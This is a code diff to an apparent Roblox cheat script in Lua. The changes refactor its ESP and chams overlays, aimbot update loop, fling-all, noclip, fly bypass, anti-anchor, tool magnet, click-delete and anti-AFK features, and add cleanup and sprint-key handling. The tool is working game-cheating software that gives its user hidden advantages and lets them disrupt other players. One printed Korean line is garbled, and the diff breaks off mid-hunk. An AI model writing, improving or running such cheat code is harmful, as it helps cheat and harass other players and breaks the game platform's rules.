@@ -175,10 +175,6 @@ local function safeHideDrawing(d)
 end
 
 local lastTriggerFire = 0
-local fpsCount = State.fpsCount
-local lastFpsTick = State.lastFpsTick
-local lastPingTick = State.lastPingTick
-local pingVal = State.pingVal
 local flingAllTarget = State.flingAllTarget
 local flingAllTime = State.flingAllTime
 local lastCameraYaw = State.lastCameraYaw
@@ -204,8 +200,18 @@ for boost, weight in pairs(bhopJumpBoostWeights) do
     end
 end
 
-local bhopOrigProps = PhysicalProperties.new(0.7, 0.3, 0.5, 1, 1)
-local bhopSlipProps = PhysicalProperties.new(bhopOrigProps.Density, bhopLowFriction, bhopOrigProps.Elasticity, 100, bhopOrigProps.ElasticityWeight)
+local bhopOrigProps, bhopRoot
+local function resetBHopSurface()
+    if bhopRoot and bhopRoot.Parent and bhopSliding then
+        bhopRoot.CustomPhysicalProperties = bhopOrigProps
+    end
+    bhopSliding = false
+    bhopRoot = nil
+    bhopCurrSpeed, bhopLastHzSpeed = bhopBaseSpeed, 0
+end
+State.resetBHopSurface = resetBHopSurface
+Utils.registerCleanup("BHopSurface", resetBHopSurface)
+local bhopSlipProps
 
 local function getNextFlingAllTarget(currentTarget)
     local candidates = {}
@@ -418,12 +424,16 @@ local function updateESPAndAimbot()
         destroyESP(p)
     end
 
-    if S.Chams then
+    if S.Chams and State.chamsByPlayer then
         State.chamsActive = true
-        for _, p in ipairs(Players:GetPlayers()) do
-            if p ~= LP and p.Character then
-                local char = p.Character
-                local hl = char:FindFirstChild("VoidChams")
+        for _, p in ipairs(activePlayers) do
+            local char = p.Character
+            local hl = State.chamsByPlayer[p]
+            if hl and (not char or hl.Parent ~= char) then
+                VH.releaseChams(p)
+                hl = nil
+            end
+            if p ~= LP and char then
                 local color = p.Team and p.Team.TeamColor.Color or Color3.fromRGB(218, 38, 38)
                 local opt = S.ChamsColor
                 if opt == "Red" then color = Color3.fromRGB(218, 38, 38)
@@ -439,31 +449,16 @@ local function updateESPAndAimbot()
                     hl.FillTransparency = 0.5
                     hl.OutlineColor = Color3.new(1, 1, 1)
                     hl.Parent = char
+                    State.chamsByPlayer[p] = hl
                 end
-                hl.FillColor = color
+                if hl.FillColor ~= color then hl.FillColor = color end
             end
         end
     elseif State.chamsActive then
-        State.chamsActive = false
-        for _, p in ipairs(Players:GetPlayers()) do
-            if p ~= LP and p.Character then local hl = p.Character:FindFirstChild("VoidChams"); if hl then hl:Destroy() end end
-        end
+        VH.clearChams()
     end
 
-    if (not State.optifineZoomActive) and (S.CameraFOV ~= 70 or S.ViewModelFOV ~= 70) then
-        local hum = getHum()
-        if hum and hum.Health > 0 then
-            local hrp = getHRP()
-            if hrp then
-                local camDist = (Camera.CFrame.Position - Camera.Focus.Position).Magnitude
-                local isFirstPerson = camDist < 0.6
-                local targetFOV = isFirstPerson and (S.ViewModelFOV or 70) or (S.CameraFOV or 70)
-                if math.abs(Camera.FieldOfView - targetFOV) > 0.01 then
-                    Camera.FieldOfView = targetFOV
-                end
-            end
-        end
-    end
+    if State.updateCameraFOV then State.updateCameraFOV() end
 
     local espEnabled = (S.ESPBoxes or S.ESPTracers or S.ESPNames or S.ESPHealth or S.ESPDistances or S.SkeletonESP or S.LineOfSight or S.OutOfViewIndicators)
     if espEnabled then
@@ -565,7 +560,7 @@ local function updateESPAndAimbot()
                             pool.indicator.PointB = pointB
                             pool.indicator.PointC = pointC
                             pool.indicator.Color = espDrawCol
-                            pool.indicator.Filled = true
+                            pool.indicator.Filled = S.OutOfViewFilled ~= false
                             pool.indicator.Transparency = 1
                             pool.indicator.Visible = true
                         end
@@ -592,14 +587,17 @@ local function updateESPAndAimbot()
                             local fill = pool.boxFill; fill.Visible = espAllowed and S.ESPBoxes and (S.ESPTransparency < 0.99) and (showFull or showCorners or showBracket or showTechHex or showTopBottom); fill.Position = topLeft; fill.Size = Vector2.new(width, height)
                             fill.Color = espDrawCol; fill.Transparency = math.clamp(1 - S.ESPTransparency, 0, 1); fill.Filled = true
 
-                            if showCorners or showBracket or showTechHex or showTopBottom then
+                            local customFrame = espAllowed and S.ESPBoxes and VH.boxFrames and VH.boxFrames.custom[boxStyle]
+                            if customFrame or showCorners or showBracket or showTechHex or showTopBottom then
                                 if not pool.corners then pool.corners = {} end
                                 if #pool.corners < 8 then
                                     for i = #pool.corners + 1, 8 do table.insert(pool.corners, newDrawing("Line")) end
                                 end
                             end
 
-                            if showCorners then
+                            if customFrame then
+                                VH.boxFrames.draw(boxStyle, topLeft.X, topLeft.Y, width, height, espDrawCol, pool.corners, VH.boxFrames.paintStroke)
+                            elseif showCorners then
                                 local len = math.clamp(math.min(width, height) * 0.22, 6, 18)
                                 local c = pool.corners
                                 local tr = Vector2.new(bottomRight.X, topLeft.Y)
@@ -857,9 +855,51 @@ end
 pcall(function() RunService:UnbindFromRenderStep("VoidESPUpdate") end)
 RunService:BindToRenderStep("VoidESPUpdate", Enum.RenderPriority.Camera.Value + 1, updateESPAndAimbot)
 
-local fpsCount, lastFpsTick, lastPingTick, pingVal = 0, tick(), tick(), 0
+-- Sample rendered frames separately from the simulation heartbeat.
+do
+    local frames, elapsed = 0, 0
+    table.insert(S.Connections, RunService.RenderStepped:Connect(function(dt)
+        if not State.uiRunning then return end
+        frames, elapsed = frames + 1, elapsed + dt
+        if elapsed < 1 then return end
+        local fps = math.floor(frames / elapsed + 0.5)
+        frames, elapsed = 0, 0
+        local ok, seconds = pcall(function() return Players.LocalPlayer:GetNetworkPing() end)
+        local ping = ok and type(seconds) == "number" and seconds > 0 and seconds < math.huge
+            and (tostring(math.floor(seconds * 1000 + 0.5)) .. " ms") or "—"
+        if UI.HUDLabel then UI.HUDLabel.Text = string.format("FPS: %d | PING: %s", fps, ping:gsub(" ms", "ms")) end
+        local age = math.floor(workspace.DistributedGameTime)
+        if S.ServerAgeHUD and hudServerAge then
+            hudServerAge.Text = string.format("Server Age: %dh %02dm %02ds", math.floor(age / 3600), math.floor(age / 60) % 60, age % 60)
+        end
+        if rowHomeFPS then rowHomeFPS:SetValue(tostring(fps)) end
+        if rowHomePing then rowHomePing:SetValue(ping) end
+        if rowPing then rowPing:SetValue(ping) end
+        if rowPlayers then rowPlayers:SetValue(string.format("%d / %d", #Players:GetPlayers(), Players.MaxPlayers)) end
+        if rowAge then rowAge:SetValue(string.format("%.2f hours", age / 3600)) end
+    end))
+end
 local flingAllTarget, flingAllTime = nil, 0
 local lastFireTouchTime = 0
+
+function State.releaseWallRun()
+    local hum = State.wallHum
+    State.wasWallRunning, State.wallHum = false, nil
+    if hum and hum.Parent and hum.PlatformStand and not S.Fly and not S.FlyBypass and not S.AirSwim and not S.HeadSitActive then
+        hum.PlatformStand = State.wallPrevious
+    end
+end
+Utils.registerCleanup("WallRun", State.releaseWallRun)
+
+State.changedAnchors = setmetatable({}, {__mode = "k"})
+function State.releaseAnchors()
+    for part in pairs(State.changedAnchors) do
+        if State.anchorCharacter and part:IsDescendantOf(State.anchorCharacter) then part.Anchored = true end
+    end
+    table.clear(State.changedAnchors)
+    State.anchorCharacter = nil
+end
+Utils.registerCleanup("AntiAnchor", State.releaseAnchors)
 
 local autoInteractPrompts = setmetatable({}, { __mode = "k" })
 local autoInteractConn = nil
@@ -943,28 +983,9 @@ local lastAirVelocity = nil
 table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
     if not State.uiRunning then return end
     pcall(function()
-        fpsCount = fpsCount + 1; local curT = tick(); local updated = false
-        if curT - lastFpsTick >= 1 then rowHomeFPS:SetValue(tostring(fpsCount)); lastFpsTick = curT; updated = true end
-        if curT - lastPingTick >= 2 then
-            lastPingTick = curT
-            task.spawn(function()
-                local t0 = tick(); RunService.Heartbeat:Wait(); pingVal = math.max(1, math.floor((tick() - t0) * 1000))
-                pcall(function()
-                    rowHomePing:SetValue(pingVal .. "ms"); rowPing:SetValue(pingVal .. "ms")
-                    rowPlayers:SetValue(string.format("%d / %d", #Players:GetPlayers(), Players.MaxPlayers))
-                    rowAge:SetValue(string.format("%.2f hours", Workspace.DistributedGameTime / 3600))
-                    UI.HUDLabel.Text = string.format("FPS: %d | PING: %dms", fpsCount, pingVal)
-                end)
-            end)
-        elseif updated then UI.HUDLabel.Text = string.format("FPS: %d | PING: %dms", fpsCount, pingVal) end
-        if S.ServerAgeHUD and hudServerAge then
-            local secs = math.floor(Workspace.DistributedGameTime); local mins = math.floor(secs / 60); local hrs = math.floor(mins / 60)
-            mins = mins % 60; secs = secs % 60; hudServerAge.Text = string.format("Server Age: %dh %dm %ds", hrs, mins, secs)
-        end
         if Utils and Utils.syncRobloxNametagVisibility then
             pcall(Utils.syncRobloxNametagVisibility)
         end
-        if updated then fpsCount = 0 end
     end)
 
     local myChar = getChar(); local myHRP = getHRP(); local myHum = getHum()
@@ -980,14 +1001,23 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
     end
     lastCameraYaw = currentYaw
 
-    if S.AntiAnchor and myChar then
-        pcall(function() for _, part in ipairs(myChar:GetDescendants()) do if part:IsA("BasePart") and part.Anchored then part.Anchored = false end end end)
+    if not S.AntiAnchor or State.anchorCharacter ~= myChar or S.GhostMode then
+        if State.anchorCharacter then State.releaseAnchors() end
+    end
+    if S.AntiAnchor and not S.GhostMode and myChar then
+        State.anchorCharacter = myChar
+        for _, part in ipairs(myChar:GetDescendants()) do
+            if part:IsA("BasePart") and part.Anchored then
+                State.changedAnchors[part] = true
+                part.Anchored = false
+            end
+        end
     end
     if S.AntiSit and not S.DriftActive and myHum and myHum.Sit then pcall(function() myHum.Sit = false end) end
     if S.NoRecoil and myHum then pcall(function() myHum.CameraOffset = Vector3.zero end) end
     if S.Fly then pcall(updateFlyVelocity) end
 
-    if S.InstantRespawn and myHum and myHum.Health <= 0 then task.wait(); LP:LoadCharacter() end
+    if S.InstantRespawn and myHum and myHum.Health <= 0 then Utils.requestRespawnOnce(myHum) end
 
     if S.FlyBypass and (S.FlyBypassVersion == "V1") and myHum and myHRP then
         myHum.PlatformStand = true
@@ -1033,39 +1063,18 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
             if myHRP:FindFirstChild("VoidFlyBV") then myHRP.VoidFlyBV:Destroy() end
             if myHRP:FindFirstChild("VoidFlyBG") then myHRP.VoidFlyBG:Destroy() end
         end
-        if myHum and not S.Fly and not S.AirSwim and not S.HeadSitActive then myHum.PlatformStand = false end
     end
 
     pcall(function()
-        if S.Climb and myChar and myHRP and myHum then
-            local flatMove = Vector3.new(myHum.MoveDirection.X, 0, myHum.MoveDirection.Z)
-            local stickForward = (flatMove.Magnitude > 0.15) and (myHRP.CFrame.LookVector:Dot(flatMove.Unit) > 0.25)
-            if UserInputService:IsKeyDown(Enum.KeyCode.W) or stickForward then
-                local rayParams = RaycastParams.new(); rayParams.FilterType = Enum.RaycastFilterType.Exclude; rayParams.FilterDescendantsInstances = {myChar}
-                local result = Workspace:Raycast(myHRP.Position, myHRP.CFrame.LookVector * 3, rayParams)
-                if result and result.Instance then
-                    myHum.PlatformStand = true
-                    myHRP.AssemblyLinearVelocity = (myHRP.CFrame.LookVector * 3) + Vector3.new(0, S.ClimbSpeed, 0)
-                    State.wasClimbing = true
-                else
-                    if State.wasClimbing then
-                        State.wasClimbing = false
-                        myHum.PlatformStand = false
-                        myHRP.AssemblyLinearVelocity = (myHRP.CFrame.LookVector * 15) + Vector3.new(0, 45, 0)
-                        myHum:ChangeState(Enum.HumanoidStateType.Jumping)
-                    else
-                        myHum.PlatformStand = false
-                    end
-                end
-            else
-                State.wasClimbing = false
-                myHum.PlatformStand = false
-            end
+        if State.updateClimb and (S.Climb or State.wasClimbing) then
+            State.updateClimb(myChar, myHRP, myHum)
         end
     end)
 
     pcall(function()
-        if S.WallRun and myChar and myHRP and myHum then
+        if State.wallHum and State.wallHum ~= myHum then State.releaseWallRun() end
+        if S.WallRun and myChar and myHRP and myHum and not S.Fly and not S.FlyBypass
+            and not State.isBindingKey and not UserInputService:GetFocusedTextBox() then
             local flatMove = Vector3.new(myHum.MoveDirection.X, 0, myHum.MoveDirection.Z)
             local stickForward = (flatMove.Magnitude > 0.15) and (myHRP.CFrame.LookVector:Dot(flatMove.Unit) > 0.20)
             if (UserInputService:IsKeyDown(Enum.KeyCode.W) or stickForward) and myHum.FloorMaterial == Enum.Material.Air then
@@ -1073,6 +1082,7 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
                 local rightRay = Workspace:Raycast(myHRP.Position, myHRP.CFrame.RightVector * 3, rayParams)
                 local leftRay = Workspace:Raycast(myHRP.Position, -myHRP.CFrame.RightVector * 3, rayParams)
                 if rightRay or leftRay then
+                    if not State.wallHum then State.wallHum, State.wallPrevious = myHum, myHum.PlatformStand end
                     myHum.PlatformStand = true
                     local upVel = Vector3.new(0, 5, 0)
                     local fwdVel = myHRP.CFrame.LookVector * 25
@@ -1080,26 +1090,29 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
                     State.wasWallRunning = true
                 else
                     if State.wasWallRunning then
-                        State.wasWallRunning = false
-                        myHum.PlatformStand = false
+                        State.releaseWallRun()
                         myHRP.AssemblyLinearVelocity = (myHRP.CFrame.LookVector * 15) + Vector3.new(0, 40, 0)
                         myHum:ChangeState(Enum.HumanoidStateType.Jumping)
-                    else
-                        myHum.PlatformStand = false
                     end
                 end
-            else
-                State.wasWallRunning = false
-                myHum.PlatformStand = false
+            elseif State.wallHum then
+                State.releaseWallRun()
             end
+        elseif State.wallHum then
+            State.releaseWallRun()
         end
     end)
 
     pcall(function()
         if myHum then
             if not S.DriftActive then
-                local isSprinting = (S.SprintEnabled and UserInputService:IsKeyDown(Enum.KeyCode.LeftShift)) or State.mobileSprintHold
-                if isSprinting then myHum.WalkSpeed = S.SprintSpeed elseif S.ForceWalkSpeed then myHum.WalkSpeed = S.WalkSpeed end
+                local isSprinting = (S.SprintEnabled and State.shiftSprintHeld) or State.mobileSprintHold
+                if isSprinting then
+                    Utils.updateSprint(myHum)
+                else
+                    Utils.releaseSprint()
+                    if S.ForceWalkSpeed then myHum.WalkSpeed = S.WalkSpeed end
+                end
             end
             if S.ForceJumpPower then myHum.UseJumpPower = true; myHum.JumpPower = S.JumpPower end
         end
@@ -1107,6 +1120,13 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
 
     pcall(function()
         if S.BHop and myHRP and myHum then
+            if bhopRoot ~= myHRP then
+                resetBHopSurface()
+                bhopRoot = myHRP
+                bhopOrigProps = myHRP.CustomPhysicalProperties
+                local props = bhopOrigProps or myHRP.CurrentPhysicalProperties
+                bhopSlipProps = PhysicalProperties.new(props.Density, bhopLowFriction, props.Elasticity, 100, props.ElasticityWeight)
+            end
             local horizVel = myHRP.Velocity * Vector3.new(1, 0, 1)
             local hzSpeedNow = horizVel.Magnitude
 
@@ -1118,7 +1138,7 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
             end
             bhopLastHzSpeed = hzSpeedNow
 
-            if myHum.FloorMaterial == Enum.Material.Air and myHum.MoveDirection.Magnitude > 0 then
+            if S.BHopAutoStrafe and myHum.FloorMaterial == Enum.Material.Air and myHum.MoveDirection.Magnitude > 0 then
                 local airAccel = 20
                 local wishDir = myHum.MoveDirection.Unit
                 local projSpeed = horizVel:Dot(wishDir)
@@ -1157,11 +1177,7 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
                 myHum.WalkSpeed = bhopCurrSpeed
             end
         else
-            if bhopSliding then
-                bhopSliding = false
-                if myHRP then myHRP.CustomPhysicalProperties = bhopOrigProps end
-            end
-            bhopCurrSpeed = bhopBaseSpeed
+            if bhopRoot then resetBHopSurface() end
         end
     end)
 
@@ -1221,8 +1237,8 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
     end)
 
     pcall(function()
-        if S.AntiVoid and myHRP and hum and hum.Health > 0 then
-            local isGrounded = (hum.FloorMaterial ~= Enum.Material.Air) and math.abs(myHRP.AssemblyLinearVelocity.Y) < 3
+        if S.AntiVoid and myHRP and myHum and myHum.Health > 0 then
+            local isGrounded = (myHum.FloorMaterial ~= Enum.Material.Air) and math.abs(myHRP.AssemblyLinearVelocity.Y) < 3
             if isGrounded and myHRP.Position.Y > (S.AntiVoidY or -500) then
                 S.LastSafePosition = myHRP.CFrame
             elseif myHRP.Position.Y <= (S.AntiVoidY or -500) then
@@ -1230,7 +1246,7 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
                     S.LastAntiVoidTime = tick()
                     myHRP.AssemblyLinearVelocity = Vector3.zero
                     myHRP.AssemblyAngularVelocity = Vector3.zero
-                    if S.LastSafePosition then
+                    if typeof(S.LastSafePosition) == "CFrame" and S.LastSafePosition.Position.Y > (S.AntiVoidY or -500) then
                         myHRP.CFrame = S.LastSafePosition + Vector3.new(0, 3, 0)
                     else
                         myHRP.CFrame = CFrame.new(myHRP.Position.X, (S.AntiVoidY or -500) + 40, myHRP.Position.Z)
@@ -1248,7 +1264,7 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
         end
     end)
 
-    pcall(function() if S.GravityEnabled then Workspace.Gravity = S.CustomGravity end end)
+    if S.GravityEnabled and State.applyGravity then State.applyGravity() end
 
     pcall(function()
         if S.FullBright then
@@ -1261,10 +1277,11 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
         end
     end)
 
-    pcall(function() if S.Spin and myHRP then myHRP.CFrame = myHRP.CFrame * CFrame.Angles(0, math.rad(S.SpinSpeed), 0) end end)
+    pcall(function() if S.Spin and myHRP then myHRP.CFrame = myHRP.CFrame * CFrame.Angles(0, math.rad(S.SpinSpeed) * math.min(dt, 0.1) * 60, 0) end end)
 
     pcall(function()
         if S.AutoInteract and myHRP then
+            if State.isBindingKey or UserInputService:GetFocusedTextBox() then return end
             if not autoInteractActive then
                 startAutoInteractCache()
             end
@@ -1325,19 +1342,19 @@ table.insert(S.Connections, RunService.Heartbeat:Connect(function(dt)
     end)
 
     pcall(function()
-        if S.ToolMagnet and myHRP then
+        if S.ToolMagnet and myHRP and not State.isBindingKey and not UserInputService:GetFocusedTextBox() then
             local now = tick()
             if not State.lastToolMagnetTick or (now - State.lastToolMagnetTick) >= 0.2 then
                 State.lastToolMagnetTick = now
                 for _, item in ipairs(Workspace:GetDescendants()) do
-                    if item:IsA("Tool") and item:FindFirstChild("Handle") then item.Handle.CFrame = myHRP.CFrame end
+                    if item:IsA("Tool") and item.Parent == Workspace and item:FindFirstChild("Handle") then item.Handle.CFrame = myHRP.CFrame end
                 end
             end
         end
     end)
 
     pcall(function()
-        if S.AutoJump and myHum and myHRP and myHum.FloorMaterial ~= Enum.Material.Air then
+        if S.AutoJump and myHum and myHRP and not State.isBindingKey and not UserInputService:GetFocusedTextBox() and myHum.FloorMaterial ~= Enum.Material.Air then
             local edgeRay = Ray.new(myHRP.Position + (myHRP.CFrame.LookVector * 2), Vector3.new(0, -5, 0))
             local hit = Workspace:FindPartOnRay(edgeRay, myChar)
             if not hit then myHum:ChangeState(Enum.HumanoidStateType.Jumping) end
@@ -1462,7 +1479,7 @@ task.spawn(function()
                 local oldGyro = root:FindFirstChild("_wasorWalkFlingGyro")
                 if oldGyro then pcall(function() oldGyro:Destroy() end) end
 
-                if not S.ForceWalkSpeed and not S.TallAnim and not S.DriftActive and not (S.SprintEnabled and UserInputService:IsKeyDown(Enum.KeyCode.LeftShift)) then
+                if not S.ForceWalkSpeed and not S.TallAnim and not S.DriftActive and not (S.SprintEnabled and State.shiftSprintHeld) then
                     if S.WalkFlingSpeed and hum.WalkSpeed ~= S.WalkFlingSpeed then
                         hum.WalkSpeed = S.WalkFlingSpeed
                     end
@@ -1524,14 +1541,22 @@ task.spawn(function()
 end)
 
 local wasNoclipping = false
-local noclipOrigCanCollide = {}
+local noclipOrigCanCollide = setmetatable({}, {__mode = "k"})
+local function releaseCollisions()
+    for part, original in pairs(noclipOrigCanCollide) do
+        if part.Parent and not part.CanCollide then part.CanCollide = original end
+    end
+    table.clear(noclipOrigCanCollide)
+    wasNoclipping = false
+end
+Utils.registerCleanup("NoclipCollision", releaseCollisions)
 local lastNoclipChar = nil
 
 table.insert(S.Connections, RunService.Stepped:Connect(function()
     if not State.uiRunning then return end
     local char = getChar()
     if char ~= lastNoclipChar then
-        noclipOrigCanCollide = {}
+        releaseCollisions()
         lastNoclipChar = char
     end
 
@@ -1553,29 +1578,9 @@ table.insert(S.Connections, RunService.Stepped:Connect(function()
         end
         wasNoclipping = true
     elseif wasNoclipping then
-        wasNoclipping = false
         local otherNoclipHolding = (S.FlyBypass and S.FlyBypassVersion ~= "V1" and S.FlyBypassAutoNoclip ~= false)
-            or S.HeadSitActive
-            or (State.activeTeleportTween ~= nil)
-        if char and not otherNoclipHolding then
-            for _, p in ipairs(char:GetDescendants()) do
-                if p:IsA("BasePart") then
-                    if p.Name == "HumanoidRootPart" then
-                        p.CanCollide = false
-                    elseif not p:IsA("Accessory") and not p:FindFirstAncestorOfClass("Accessory") and not p:FindFirstAncestorOfClass("Tool") then
-                        local isTorsoOrHead = (p.Name == "Torso" or p.Name == "UpperTorso" or p.Name == "LowerTorso" or p.Name == "Head")
-                        if isTorsoOrHead then
-                            p.CanCollide = true
-                        elseif noclipOrigCanCollide[p] ~= nil then
-                            p.CanCollide = noclipOrigCanCollide[p]
-                        end
-                    elseif noclipOrigCanCollide[p] ~= nil then
-                        p.CanCollide = noclipOrigCanCollide[p]
-                    end
-                end
-            end
-        end
-        noclipOrigCanCollide = {}
+            or S.HeadSitActive or State.activeTeleportTween ~= nil
+        if not otherNoclipHolding then releaseCollisions() end
     end
 end))
 
@@ -1620,7 +1625,11 @@ local function performClickDeletePart(target)
         if not s or (target and target.Parent) then
             pcall(function() target.Parent = nil end)
         end
-        notify("Deleted: " .. delName, Color3.fromRGB(50, 195, 75))
+        if not target.Parent then
+            notify("Deleted: " .. delName, Color3.fromRGB(50, 195, 75))
+        else
+            notify("Could not remove " .. delName, UI.PALETTE.TextMuted)
+        end
     end
 end
 
@@ -1826,8 +1835,9 @@ table.insert(S.Connections, UserInputService.InputBegan:Connect(function(inp, gp
     end
 
     local handledByKey = false
-    if k == Enum.KeyCode.LeftShift then
-        if S.SprintEnabled and not isModDisabled("Sprint Speed Boost", "Sprint") then local hum = getHum(); if hum then hum.WalkSpeed = S.SprintSpeed end end
+    if k ~= Enum.KeyCode.Unknown and k == S.SprintKey then
+        handledByKey = true
+        Utils.beginSprintHold(k)
     elseif S.FlyKey and S.FlyKey ~= Enum.KeyCode.Unknown and k == S.FlyKey then
         handledByKey = true
         if not isModDisabled("Fly Mode", "Fly") then
@@ -1860,15 +1870,12 @@ table.insert(S.Connections, UserInputService.InputBegan:Connect(function(inp, gp
         handledByKey = true
         if not isModDisabled("Jump Power") then
             S.ForceJumpPower = not S.ForceJumpPower; local hum = getHum()
-            if hum then if S.ForceJumpPower then hum.UseJumpPower = true; hum.JumpPower = S.JumpPower else hum.UseJumpPower = (State.gameDefaultUseJumpPower ~= nil) and State.gameDefaultUseJumpPower or true; hum.JumpPower = State.gameDefaultJumpPower or 50 end end
+            if hum then if S.ForceJumpPower then hum.UseJumpPower = true; hum.JumpPower = S.JumpPower else hum.UseJumpPower = State.gameDefaultUseJumpPower ~= false; hum.JumpPower = State.gameDefaultJumpPower or 50 end end
             notify("Jump Power " .. (S.ForceJumpPower and "ON" or "OFF"), Color3.fromRGB(218, 170, 42)); local mod = moduleButtons["Jump Power"]; if mod then mod.SetActive(S.ForceJumpPower) end; saveConfig()
         end
     elseif S.GhostKey and S.GhostKey ~= Enum.KeyCode.Unknown and k == S.GhostKey then
         handledByKey = true
-        if not isModDisabled("Ghost Mode") then
-            S.GhostMode = not S.GhostMode; if S.GhostMode then enableGhostMode() else disableGhostMode() end
-            local mod = moduleButtons["Ghost Mode"]; if mod then mod.SetActive(S.GhostMode) end
-        end
+        State.triggerToggleGhost()
     elseif S.BlinkKey and S.BlinkKey ~= Enum.KeyCode.Unknown and k == S.BlinkKey then
         handledByKey = true
         if not isModDisabled("Blink Teleport", "Blink") then
@@ -1998,27 +2005,38 @@ table.insert(S.Connections, UserInputService.InputBegan:Connect(function(inp, gp
     end
 end))
 
-table.insert(S.Connections, UserInputService.InputEnded:Connect(function(inp, gpe)
-    if not State.uiRunning then return end
-    if gpe then return end
-    if inp.KeyCode == Enum.KeyCode.LeftShift then
-        if S.SprintEnabled and not isModDisabled("Sprint Speed Boost", "Sprint") then local hum = getHum(); if hum then hum.WalkSpeed = (S.ForceWalkSpeed and S.WalkSpeed) or (State.gameDefaultSpeed or 16) end end
-    end
+table.insert(S.Connections, UserInputService.InputEnded:Connect(function(inp)
+    if inp.KeyCode == State.sprintHeldKey then Utils.endSprintHold() end
+end))
+
+table.insert(S.Connections, UserInputService.WindowFocusReleased:Connect(function()
+    State.mobileSprintHold = false
+    Utils.endSprintHold()
 end))
 
 table.insert(S.Connections, UserInputService.JumpRequest:Connect(function()
+    if not State.uiRunning or State.isBindingKey or UserInputService:GetFocusedTextBox() then return end
     if S.InfJump and not isModDisabled("Infinite Jump") then local hum = getHum(); if hum then hum:ChangeState(Enum.HumanoidStateType.Jumping) end end
-    if S.AirWalk and S.AirWalkPlat then pcall(function() S.AirWalkPlat:Destroy() end); S.AirWalkPlat = nil end
+    if S.AirWalk and S.AirWalkPlat then S.AirWalkPlat:Destroy(); S.AirWalkPlat = nil end
+end))
+
+table.insert(S.Connections, LP.CharacterRemoving:Connect(function()
+    if S.AirWalkPlat then S.AirWalkPlat:Destroy(); S.AirWalkPlat = nil end
+    if S.FloatBody then S.FloatBody:Destroy(); S.FloatBody = nil end
+    if S.WaterPlat then S.WaterPlat:Destroy(); S.WaterPlat = nil end
+    S.LastSafePosition, S.LastAntiVoidTime = nil, nil
+    Utils.stopCustomIdle()
 end))
 
 local function onCharSpawn(char)
+    local function current()
+        return State.uiRunning and char.Parent and LP.Character == char
+    end
     task.wait(0.5)
+    if not current() then return end
     local hum = char:WaitForChild("Humanoid", 5)
     local hrp = char:WaitForChild("HumanoidRootPart", 5)
-    if hrp then
-        bhopOrigProps = hrp.CustomPhysicalProperties or PhysicalProperties.new(0.7, 0.3, 0.5, 1, 1)
-        bhopSlipProps = PhysicalProperties.new(bhopOrigProps.Density, bhopLowFriction, bhopOrigProps.Elasticity, 100, bhopOrigProps.ElasticityWeight)
-    end
+    if not current() then return end
     if hum then
         if not S.ForceWalkSpeed and not S.TallAnim and not S.SprintEnabled and not S.BHop and not S.WalkFling and not S.DriftActive then
             State.gameDefaultSpeed = hum.WalkSpeed
@@ -2029,21 +2047,23 @@ local function onCharSpawn(char)
         end
         local gDefSpeed = State.gameDefaultSpeed or hum.WalkSpeed or 16
         local gDefJumpPower = State.gameDefaultJumpPower or hum.JumpPower or 50
-        local gDefUseJumpPower = (State.gameDefaultUseJumpPower ~= nil) and State.gameDefaultUseJumpPower or hum.UseJumpPower
+        local gDefUseJumpPower = State.gameDefaultUseJumpPower
+        if gDefUseJumpPower == nil then gDefUseJumpPower = hum.UseJumpPower end
         hum.UseJumpPower = S.ForceJumpPower and true or gDefUseJumpPower
         hum.WalkSpeed = (S.ForceWalkSpeed and S.WalkSpeed) or gDefSpeed
         hum.JumpPower = (S.ForceJumpPower and S.JumpPower) or gDefJumpPower
 
         local bhopJumpConn
         bhopJumpConn = hum.Jumping:Connect(function()
-            if not S.BHop then return end
+            if not S.BHop or not State.uiRunning or char ~= LP.Character then return end
             local chosenBoost = bhopWeightedJumpBoosts[math.random(1, #bhopWeightedJumpBoosts)]
             bhopCurrSpeed = math.min(bhopCurrSpeed + chosenBoost, bhopSpeedCap)
             hum.WalkSpeed = bhopCurrSpeed
             bhopSliding = false
             local curHrp = getHRP()
-            if curHrp then
+            if curHrp and curHrp == bhopRoot then
                 curHrp.CustomPhysicalProperties = bhopOrigProps
+                if not S.BHopAutoStrafe then return end
                 local airAccel = 25
                 local horizVel = curHrp.Velocity * Vector3.new(1, 0, 1)
                 if hum.MoveDirection.Magnitude > 0 then
@@ -2060,8 +2080,16 @@ local function onCharSpawn(char)
         end)
         table.insert(S.Connections, bhopJumpConn)
     end
-    if S.Fly then task.wait(0.1); flyOn() end
-    if S.Float then task.wait(0.1); toggleFloat(true) end
+    if S.Fly then
+        task.wait(0.1)
+        if not current() then return end
+        if S.Fly then flyOn() end
+    end
+    if S.Float then
+        task.wait(0.1)
+        if not current() then return end
+        if S.Float then toggleFloat(true) end
+    end
     if S.TallAnim then applyTallAnimations(char) end
     if S.CustomIdleAnim then applyCustomIdle(char) end
     if S.GodMode then applyGodMode(char) end
@@ -2141,7 +2169,7 @@ table.insert(S.Connections, Players.PlayerRemoving:Connect(function(p)
 end))
 
 table.insert(S.Connections, LP.Idled:Connect(function()
-    if S.AntiAFK then pcall(function() VirtualUser:CaptureController(); VirtualUser:ClickButton2(Vector2.new()) end) end
+    if State.uiRunning and S.AntiAFK then pcall(function() VirtualUser:CaptureController(); VirtualUser:ClickButton2(Vector2.new()) end) end
 end))
 
 pcall(connectConsoleLogger)
@@ -2171,7 +2199,7 @@ print("자유롭게 스스로 선택을 내리십시오(현명한 판단을 내�
         local activeInServer = {}
 
         for _, u in ipairs(activeUsers) do
-            if u.job_id == JobId and u.username ~= Username then
+            if u.job_id == JobId and type(u.username) == "string" and u.username ~= Username then
                 activeInServer[u.username] = u
             end
         end
@@ -2223,8 +2251,7 @@ print("자유롭게 스스로 선택을 내리십시오(현명한 판단을 내�
                     local label = Instance.new("TextLabel")
                     label.Size = UDim2.new(1, 0, 1, 0)
                     label.BackgroundTransparency = 1
-                    local roleText = userData.is_admin and "👑 ADMIN" or (userData.executor or "Script User")
